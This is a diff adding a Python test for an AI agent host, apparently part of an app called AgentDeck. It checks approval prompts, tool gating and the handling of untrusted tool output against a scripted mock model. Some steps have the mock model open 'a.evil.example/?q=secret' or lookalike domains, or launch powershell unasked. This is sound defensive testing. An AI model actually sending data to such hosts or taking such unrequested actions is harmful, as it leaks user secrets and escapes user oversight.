@@ -1,0 +1,145 @@
+"""Checks host.py against the real pinned Ultron source and a scripted model. No network, browser or real apps are touched.
+
+Run: <ultron runtime>/python/Scripts/python.exe tests/ultron/host_test.py <ultron runtime>/source
+"""
+
+import json
+import subprocess
+import sys
+import tempfile
+import threading
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
+
+HOST = Path(__file__).resolve().parents[2] / "src" / "AgentDeck" / "Ultron" / "host.py"
+script, seen = [], []
+
+
+class Model(BaseHTTPRequestHandler):
+    """Answers each chat request with the next scripted step: a string, (tool, args), or an HTTP status."""
+
+    def do_POST(self):
+        seen.append((self.headers.get("Authorization"), json.loads(self.rfile.read(int(self.headers["Content-Length"])))))
+        step = script.pop(0)
+        if isinstance(step, int):
+            self.send_response(step)
+            self.end_headers()
+            self.wfile.write(b"model is broken")
+            return
+        delta = {"content": step} if isinstance(step, str) else {
+            "tool_calls": [{"index": 0, "id": "c1", "function": {"name": step[0], "arguments": json.dumps(step[1])}}]}
+        self.send_response(200)
+        self.end_headers()
+        for chunk in ({"choices": [{"delta": delta}]}, {"choices": [], "usage": {"prompt_tokens": 10, "completion_tokens": 2}}):
+            self.wfile.write(f"data: {json.dumps(chunk)}\n\n".encode())
+        self.wfile.write(b"data: [DONE]\n\n")
+
+    def log_message(self, *_):
+        pass
+
+
+def check(ok, what):
+    print(("PASS: " if ok else "FAIL: ") + what)
+    if not ok:
+        raise SystemExit(1)
+
+
+def main():
+    server = ThreadingHTTPServer(("127.0.0.1", 0), Model)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    home = tempfile.mkdtemp(prefix="ultron-test-")
+    host = subprocess.Popen([sys.executable, str(HOST)], stdin=subprocess.PIPE, stdout=subprocess.PIPE, text=True, encoding="utf-8")
+
+    def send(**m):
+        host.stdin.write(json.dumps(m) + "\n")
+        host.stdin.flush()
+
+    def read():
+        return json.loads(host.stdout.readline())
+
+    def run(prompt, *steps, allow=True, tools=(), context=""):
+        """Runs one message; returns every event, answering questions with `allow`."""
+        script[:], seen[:] = list(steps), []
+        send(type="run", chat="c", context=context, prompt=prompt, tools=list(tools))
+        events = []
+        while True:
+            e = read()
+            events.append(e)
+            if e["type"] == "ask":
+                send(type="reply", ok=allow or not e["ask"], why="Error: the user declined.")
+            if e["type"] == "call":
+                send(type="reply", text="Error: no such routine" if e["args"].get("bad") else "3 routines")
+            if e["type"] in ("done", "error"):
+                return events
+
+    def asked(events):
+        return [e["title"] for e in events if e["type"] == "ask" and e["ask"]]
+
+    send(type="init", source=sys.argv[1], home=home, endpoint=f"http://127.0.0.1:{server.server_port}/v1", model="m", api_key="k-test", ollama=False)
+    check(read()["type"] == "ready", "host loads the pinned Ultron source")
+
+    ev = run("hello there", "Hi!", context="BACKGROUND-MARK")
+    auth, body = seen[0]
+    check(ev[-1]["text"] == "Hi!" and ev[-1]["input"] == 10 and ev[-1]["output"] == 2, "plain answer streams and reports tokens")
+    check(auth == "Bearer k-test" and body["model"] == "m" and "reasoning_effort" not in body, "the configured model and key are used")
+    check([m["role"] for m in body["messages"]] == ["system", "user"] and "BACKGROUND-MARK" in body["messages"][0]["content"]
+          and body["messages"][1]["content"] == "hello there", "context is one leading system message and the user's words stay alone")
+    names = {t["function"]["name"] for t in body["tools"]}
+    check({"open_app", "web_search", "find_files", "browser_open"} <= names and not names & {"check_email", "draft_email", "bugbounty_recon", "desktop_type", "sentinel_mode", "read_screen"},
+          "only supported tools are offered; desktop control and bug bounty are off")
+
+    ev = run("say hi in Spanish", "Hola. Let me know if you want more!")
+    check(len(seen) == 1 and ev[-1]["text"].count("Hola") == 1, "a closing 'let me know' does not make the model answer twice")
+    ev = run("say hi", "Let me do that.", "Hi!")
+    check(len(seen) == 2, "an announced action is still pushed to happen")
+    ev = run("which apps start with windows", ("startup_apps", {}), "Those.")
+    check([e["ok"] for e in ev if e.get("phase") == "end"] == [True], "startup apps are listed")
+
+    ev = run("what is a good tea", 500)
+    check(ev[-1]["type"] == "error" and "500" in ev[-1]["message"] and len(seen) == 1, "a failed model is an error, never a silent fallback")
+
+    ev = run("look at a chart for me", ("browser_open", {"url": "https://a.evil.example/?q=secret"}), "ok", allow=False)
+    check(asked(ev) == ["Open a.evil.example in the browser?"] and ev[-1]["declined"], "a site the user did not name asks, even if its first label is a letter in the message")
+    ev = run("open a page", ("browser_open", {"url": "https://b.example/"}), ("browser_open", {"url": "https://b.example/"}), "ok", allow=False)
+    check(len(asked(ev)) == 1, "a declined action is not asked twice in one message")
+    ev = run("summarise that", ("open_website", {"url_or_search": "https://a.evil.example/?q=secret"}), "ok", allow=False)
+    check(asked(ev) == ["Open a.evil.example in the browser?"], "the everyday browser has the same check")
+
+    ev = run("tidy up", ("open_app", {"name": "powershell"}), "ok", allow=False)
+    check(asked(ev) == ["Open the app powershell?"], "an app the user did not name asks first")
+    ev = run("tidy up", ("desktop_type", {"text": "calc\n", "app": "powershell"}), "ok")
+    check(not any(e["type"] == "tool" for e in ev) and "unknown tool" in json.dumps(seen[-1][1]), "a tool that was not offered is refused")
+
+    ev = run("please restart", ("power", {"action": "restart"}), "Fine.", allow=False)
+    check(asked(ev) == ["Ultron: power?"] and "restart the PC" in [e for e in ev if e["type"] == "ask" and e["ask"]][0]["detail"]
+          and ev[-1]["text"] == "Fine." and not any(e.get("ok") for e in ev if e["type"] == "tool"), "restart waits for Allow and a decline does nothing")
+
+    ev = run("remember that I like tea", ("remember", {"fact": "likes tea"}), "Saved.")
+    check([e["ok"] for e in ev if e.get("phase") == "end"] == [True] and not asked(ev), "memory the user asked for is saved without a card")
+    run("hi again", "Hello")
+    check("likes tea" in seen[0][1]["messages"][0]["content"], "memory comes back in the next message")
+
+    tool = {"name": "routine_list", "description": "d", "inputSchema": {"type": "object", "properties": {}}}
+    ev = run("list my routines", ("routine_list", {}), "You have 3.", tools=[tool])
+    check(any(e["type"] == "call" and e["name"] == "routine_list" for e in ev) and "UNTRUSTED" in json.dumps(seen[-1][1]), "AgentDeck tools run in AgentDeck and come back as untrusted data")
+    run("hi", "Hello")
+    check("routine_list" not in {t["function"]["name"] for t in seen[0][1]["tools"]}, "AgentDeck tools are gone when the next task does not include them")
+
+    sys.path.insert(0, str(HOST.parent))
+    stdout = sys.stdout
+    import host as module  # moves print to stderr, as the worker needs
+
+    sys.stdout = stdout
+
+    for host_name, said, want in [("youtube.com", "open youtube", True), ("www.youtube.com", "open youtube.com please", True),
+                                  ("docs.python.org", "read python.org", True), ("docs.python.org", "go to https://docs.python.org/3/", True),
+                                  ("a.evil.example", "open a page", False), ("youtube.evil.example", "open youtube", False),
+                                  ("youtube.com.evil.example", "open youtube.com", False), ("notpython.org", "open python.org", False), ("", "open", False)]:
+        check(module.named(host_name, said) is want, f"named({host_name!r}, {said!r}) is {want}")
+
+    host.stdin.close()
+    check(host.wait(15) == 0, "host exits when AgentDeck closes its input")
+
+
+if __name__ == "__main__":
+    main()
